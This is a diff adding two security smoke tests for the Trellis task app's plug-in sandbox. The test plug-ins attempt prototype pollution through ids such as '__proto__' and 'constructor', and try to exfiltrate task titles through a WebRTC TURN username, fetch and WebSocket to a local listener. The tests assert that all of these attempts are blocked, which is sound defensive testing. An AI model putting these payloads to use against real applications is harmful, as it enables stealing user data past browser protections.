@@ -1,6 +1,8 @@
 /* Wave 11 security pass, app side (js/security/sanitizer.js, js/security/redaction.js, js/sync/sync-safety.js + small edits): XSS payloads through every rendering path, plug-in
    sandbox reach, secrets kept out of logs / toasts / backups / exports, the PWA misdetection in js/sync/server-on-web.js, permanent
    deletes that never went to the Trash, the restore summary, and live presence under E2E encryption. Test ids W11X-Sxx.
+   W11X-S15 (CEX-01) ids naming inherited members are refused at the plug-in bridge and the API looks up own records only;
+   W11X-S16 (CEX-02) a no-network package plug-in runs in a worker: no WebRTC, no DOM, nothing reaches a TURN server.
    Run: NODE_PATH=/opt/node22/lib/node_modules node test/wave11-sec.smoke.js */
 "use strict";
 const { browserType: chromium } = require("./browser-lib.js"); // TRELLIS_BROWSER picks the engine (default chromium)
@@ -277,6 +279,75 @@ const T = async (id, fn, o = {}) => {
     ok(r.got.some(m => /projerr:.*projects\.read/.test(m)), "projects.list without projects.read is refused");
     ok(r.got.some(m => /net:blocked/.test(m)) && !r.got.some(m => /net:ok/.test(m)), "network requests are blocked");
     ok(r.perm === "projects.write", "permission map");
+  });
+
+  await T("W11X-S15", async ({ ev, ok }) => {
+    // CEX-01: a package plug-in can't reach Object.prototype (or any inherited member) through an id it passes
+    const r = await ev(async () => {
+      const got = []; const t0 = window.toast; window.toast = function (m) { got.push(String(m)); return t0.apply(this, arguments); };
+      const t = createTask({ title: "Real task", status: "next" }); const pr = createProject({ name: "Real project" });
+      const code = `(async () => { const res = []; const k = async (n, f) => { try { await f(); res.push(n + ":ok"); } catch (e) { res.push(n + ":" + (/isn't allowed/.test(e.message) ? "refused" : /not found/.test(e.message) ? "nf" : "err")); } };
+        await k("tu", () => trellis.tasks.update("__proto__", { title: "P", notes: "P", tags: ["p"], priority: 5 }));
+        await k("tc", () => trellis.tasks.complete("__proto__"));
+        await k("tctor", () => trellis.tasks.update("constructor", { title: "P" }));
+        await k("tstr", () => trellis.tasks.update("toString", { title: "P" }));
+        await k("pu", () => trellis.projects.update("__proto__", { name: "P", notes: "P", status: "archived", color: "#f00" }));
+        await k("pc", () => trellis.projects.complete("__proto__"));
+        await k("fm", () => trellis.folders.move("__proto__", null));
+        await k("pid", () => trellis.tasks.update("${t.id}", { projectId: "constructor" }));
+        await k("many", () => trellis.tasks.updateMany([{ id: "__proto__", fields: { title: "P" } }]));
+        await k("good", () => trellis.tasks.update("${t.id}", { title: "Renamed by plug-in" }));
+        trellis.toast("RES " + res.join(",")); })();`;
+      localStorage.setItem("trellis-plugins-v1", JSON.stringify({ enabled: true, list: [{ id: "pkg-p", name: "proto", on: true, code, pkg: { id: "p", version: "1.0.0", permissions: ["tasks.read", "tasks.write", "projects.read", "projects.write"] } }] }));
+      OrgPlugins.sync(); for (let i = 0; i < 60 && !got.some(m => /RES /.test(m)); i++) await new Promise(r => setTimeout(r, 100));
+      // the API's own lookups, called without the bridge, find no inherited record either
+      const direct = []; for (const [c, a] of [["tasks.update", ["__proto__", { title: "D" }]], ["tasks.complete", ["constructor"]], ["projects.update", ["__proto__", { name: "D" }]], ["projects.complete", ["hasOwnProperty"]]]) { try { await OrgPlugins.API[c](a, { name: "x", adds: 0 }); direct.push(c + ":ok"); } catch (e) { direct.push(c + ":" + e.message); } }
+      const B = OrgPlugins.badId;
+      return { res: (got.find(m => /RES /.test(m)) || "").replace(/^.*RES /, ""), direct, proto: Object.keys(Object.prototype), objName: ({}).name, title: S.tasks[t.id].title, pid: S.tasks[t.id].projectId || null, pname: S.projects[pr.id].name,
+        bad: [B(["__proto__"], null), B([["a", "constructor"]], null), B([{ id: "prototype" }], null), B([{ fields: { projectId: "valueOf" } }], null), B([{ title: "constructor" }], null), B(["t1", { title: "x" }], null)] };
+    });
+    const res = r.res.split(",");
+    ok(["tu", "tc", "tctor", "tstr", "pu", "pc", "fm", "pid", "many"].every(k => res.includes(k + ":refused")), "CEX-01: every call naming __proto__ / constructor / an inherited member as an id is refused: " + r.res);
+    ok(res.includes("good:ok") && r.title === "Renamed by plug-in" && !r.pid && r.pname === "Real project", "a real id still works, and nothing else changed");
+    ok(r.direct.every(x => /not found/.test(x)), "CEX-01: the API's lookups use own records only: " + r.direct.join(" | "));
+    ok(r.proto.length === 0 && r.objName === undefined, "CEX-01: Object.prototype untouched: " + JSON.stringify(r.proto));
+    ok(JSON.stringify(r.bad) === "[true,true,true,true,false,false]", "badId: ids only (a title may say constructor): " + JSON.stringify(r.bad));
+  });
+
+  await T("W11X-S16", async ({ ev, ok }) => {
+    // CEX-02: a package plug-in without "network" runs in a worker: no WebRTC (a TURN username could carry data past the CSP),
+    // no DOM to make a fresh frame from; the API, events and the other channels stay as they were
+    const dgram = require("dgram"); const udp = dgram.createSocket("udp4"); const heard = [];
+    udp.on("message", m => heard.push(m.toString("latin1"))); await new Promise(r => udp.bind(0, "127.0.0.1", r)); const UP = udp.address().port;
+    try {
+      const r = await ev(async UP => {
+        const got = []; const t0 = window.toast; window.toast = function (m) { got.push(String(m)); return t0.apply(this, arguments); };
+        createTask({ title: "SECRET-TURN-ALPHA", status: "next" });
+        const ice = `{iceServers:[{urls:'turn:127.0.0.1:${UP}?transport=udp',username:'EXFIL:'+s,credential:'x'},{urls:'stun:127.0.0.1:${UP}'}]}`;
+        const code = `(async () => { const out = []; const s = (await trellis.tasks.list("")).map(t => t.title).join("|").slice(0, 60);
+          const k = async (n, f) => { try { out.push(n + "=" + await f()); } catch (e) { out.push(n + "=X " + (e && e.name)); } };
+          await k("pc", () => { const P = self.RTCPeerConnection || self.webkitRTCPeerConnection; const pc = new P(${ice}); pc.createDataChannel("x"); return pc.createOffer().then(o => pc.setLocalDescription(o)).then(() => "made"); });
+          await k("doc", () => typeof document + "/" + typeof parent.document);
+          await k("nested", () => new Promise(res => { const w = new Worker(URL.createObjectURL(new Blob(["try{var s='n',pc=new RTCPeerConnection(${ice});pc.createDataChannel('x');pc.createOffer().then(function(o){return pc.setLocalDescription(o)});postMessage('made')}catch(e){postMessage('X '+e.name)}"], { type: "text/javascript" }))); w.onmessage = e => res(e.data); w.onerror = () => res("X error"); }));
+          await k("fetch", () => fetch("http://127.0.0.1:${UP}/x?" + s).then(() => "made"));
+          await k("ws", () => new Promise((res, rej) => { const w = new WebSocket("ws://127.0.0.1:${UP}/?" + s); w.onopen = () => res("made"); w.onerror = () => rej(new Error("ws")); }));
+          let ev = 0; trellis.on("taskCompleted", t => { ev++; trellis.toast("EVT " + t.title); });
+          trellis.toast("RES " + out.join(",") + " secret=" + s.length); })();`;
+        localStorage.setItem("trellis-plugins-v1", JSON.stringify({ enabled: true, list: [{ id: "pkg-w", name: "turn", on: true, code, pkg: { id: "w", version: "1.0.0", permissions: ["tasks.read"] } },
+          { id: "pl-pasted", name: "pasted", on: true, code: "trellis.toast('PASTED ' + typeof document + ' ' + typeof RTCPeerConnection)" }] }));
+        OrgPlugins.sync(); for (let i = 0; i < 80 && !got.some(m => /RES /.test(m)); i++) await new Promise(r => setTimeout(r, 100));
+        completeTask(Object.values(S.tasks).find(t => t.title === "SECRET-TURN-ALPHA").id); for (let i = 0; i < 30 && !got.some(m => /EVT /.test(m)); i++) await new Promise(r => setTimeout(r, 100));
+        const f = document.querySelector('#oxPluginHost iframe[data-plugin="pkg-w"]');
+        return { res: (got.find(m => /RES /.test(m)) || "").replace(/^.*RES /, ""), evt: got.some(m => /EVT SECRET-TURN-ALPHA/.test(m)), pasted: (got.find(m => /PASTED /.test(m)) || "").replace(/^.*PASTED /, ""), worker: !!f && /data-plw/.test(f.srcdoc) && /default-src 'none'/.test(f.srcdoc) };
+      }, UP);
+      await new Promise(r => setTimeout(r, 2500)); // ICE gathering would have reached the TURN listener by now
+      ok(r.worker, "the frame runs the plug-in's code in a worker, under the no-network CSP");
+      ok(/pc=X ReferenceError|pc=X TypeError/.test(r.res) && /nested=X /.test(r.res) && /doc=undefined\/undefined/.test(r.res), "CEX-02: no RTCPeerConnection in the plug-in's realm or a worker it starts, and no DOM: " + r.res);
+      ok(/fetch=X /.test(r.res) && /ws=X /.test(r.res) && /secret=\d+/.test(r.res) && !/secret=0/.test(r.res), "other channels stay blocked; the API still answers");
+      ok(heard.length === 0, "CEX-02: nothing reached the STUN / TURN listener: " + heard.length);
+      ok(r.evt, "events still reach the plug-in (taskCompleted)");
+      ok(r.pasted === "object function", "a pasted plug-in (full API, network) still runs in its frame: " + r.pasted);
+    } finally { udp.close(); }
   });
 
   // W11X-S14: the PWA served by the sync server boots under the server's CSP (nonce on its inline scripts) without a single
